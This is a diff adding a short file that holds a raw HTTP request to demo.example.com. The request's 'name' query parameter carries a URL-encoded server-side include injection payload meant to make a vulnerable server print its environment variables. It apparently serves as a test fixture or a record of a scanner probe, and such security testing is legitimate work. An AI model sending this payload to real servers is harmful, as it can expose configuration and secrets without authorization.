@@ -1,0 +1,4 @@
+GET /a?name=%3C%21--%23printenv%2B--%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
